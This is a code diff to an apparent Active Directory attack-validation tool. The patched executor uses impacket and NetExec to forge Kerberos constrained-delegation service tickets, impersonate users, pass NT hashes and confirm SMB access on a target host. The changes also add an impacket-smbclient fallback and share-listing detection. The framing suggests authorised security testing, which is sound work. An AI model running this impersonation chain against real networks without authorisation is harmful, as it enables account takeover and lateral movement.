@@ -43,6 +43,8 @@ _RE_GETST_TICKET = re.compile(r"(Saving|Updating) ticket in\s+(\S+)", re.I)
 # nxc ticket-backed access success markers.
 _RE_NXC_PWNED = re.compile(r"\(Pwn3d!\)", re.I)
 _RE_NXC_AUTH_OK = re.compile(r"\bSMB\b.*\[\+\]", re.I)
+_RE_SMB_SHARES = re.compile(r"(?m)^\s*Share Name\s+Type\s+Comment\s*$")
+_RE_IPC_SHARE = re.compile(r"(?m)^IPC\$\s+IPC\b")
 
 
 class ConstrainedDelegExecutor(ValidationExecutor):
@@ -124,7 +126,7 @@ class ConstrainedDelegExecutor(ValidationExecutor):
         target = f"{cfg.domain}/{principal}"
         extra: list[str] = []
         if cfg.nt_hash:
-            extra = ["-hashes", cfg.nt_hash]
+            extra = ["-hashes", cfg.nt_hash if ":" in cfg.nt_hash else ":" + cfg.nt_hash]
         elif cfg.aes_key:
             extra = ["-aesKey", cfg.aes_key]
         elif cfg.password is not None:
@@ -172,6 +174,9 @@ class ConstrainedDelegExecutor(ValidationExecutor):
         res = ctx.runner.run(getst_argv, timeout=cfg.tool_timeout_s,
                              env={"KRB5CCNAME": None}, cwd=str(out_dir))
         ticket = self._parse_ticket(res.stdout or "", out_dir)
+        if (ticket and Path(ticket).is_file()
+                and Path(ticket).resolve().is_relative_to(out_dir.resolve())):
+            Path(ticket).chmod(0o600)
         artifact["_reveal"].extend(service_ticket_material(
             self.technique, impersonate, ticket, spn))
         getst_ok = ticket is not None
@@ -188,18 +193,42 @@ class ConstrainedDelegExecutor(ValidationExecutor):
                              env={"KRB5CCNAME": ticket}, cwd=str(out_dir))
         out = res.stdout or ""
         nxc_ok = bool(_RE_NXC_PWNED.search(out) or _RE_NXC_AUTH_OK.search(out))
-        record("nxc_access", nxc_argv, res, nxc_ok,
-               note="pwn3d" if _RE_NXC_PWNED.search(out) else "auth" if nxc_ok else "")
+        smb_ok = False
         if not nxc_ok:
+            # NetExec may try a fresh TGT even when the cache holds the exact
+            # S4U service ticket. Impacket consumes that ticket directly.
+            commands = out_dir / ".constrained-smb.commands"
+            smb_argv = ["impacket-smbclient", "-inputfile", str(commands),
+                        "-k", "-no-pass", "-dc-ip", dc,
+                        f"{cfg.domain}/{impersonate}@{target_host}"]
+            try:
+                commands.write_text("shares\n", encoding="ascii")
+                commands.chmod(0o600)
+                smb_res = ctx.runner.run(smb_argv, timeout=cfg.tool_timeout_s,
+                                         env={"KRB5CCNAME": ticket}, cwd=str(out_dir))
+            finally:
+                commands.unlink(missing_ok=True)
+            smb_out = smb_res.stdout or ""
+            smb_ok = (smb_res.returncode == 0 and not smb_res.error
+                      and _RE_SMB_SHARES.search(smb_out) is not None
+                      and _RE_IPC_SHARE.search(smb_out) is not None
+                      and "ERROR_" not in smb_out)
+            record("impacket_smb_access", smb_argv, smb_res, smb_ok,
+                   note="service ticket accepted" if smb_ok else "")
+        access_ok = nxc_ok or smb_ok
+        if nxc_ok or not smb_ok:
+            record("nxc_access", nxc_argv, res, nxc_ok,
+                   note="pwn3d" if _RE_NXC_PWNED.search(out) else "auth" if nxc_ok else "")
+        if not access_ok:
             diag = netresolve.classify_resolution_failure(
                 cfg, target_host, out + "\n" + (res.stderr or ""))
             if diag:
                 errors.append(diag)
-        if not nxc_ok:
+        if not access_ok:
             errors.append("nxc_access_failed")
 
         terminal_fact = proof.build_terminal_fact(
-            self.terminal_kind, ok=nxc_ok, impersonated=impersonate,
+            self.terminal_kind, ok=access_ok, impersonated=impersonate,
             predicate=(f"impersonated {impersonate} to {spn} via constrained "
                        f"delegation as {cfg.domain}\\{deleg_principal}; "
                        f"ticket-backed SMB access on {target_host}"),
